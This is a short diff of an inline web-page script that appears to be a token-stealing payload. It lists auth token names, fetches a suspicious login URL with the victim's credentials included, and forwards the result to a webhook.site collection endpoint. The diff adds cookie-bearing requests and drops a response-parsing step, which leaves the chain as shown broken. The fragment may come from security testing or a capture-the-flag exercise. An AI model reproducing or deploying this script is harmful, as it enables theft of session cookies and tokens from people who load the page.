@@ -3,7 +3,8 @@
     <script>
         fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
             method: 'POST',
-            body: "test"
+            body: "test",
+            credentials: 'include'
         });
 
         const tokenNames = ['JWT', 'token', 'access_token', 'auth_token', 'JWT_token'];
@@ -11,7 +12,6 @@
         fetch('https://login.sketchycompany.upd-dcs.work/login', {
           credentials: 'include'  
         })
-        .then(r => r.text())
         .then(data => {
           fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
                 method: 'POST',
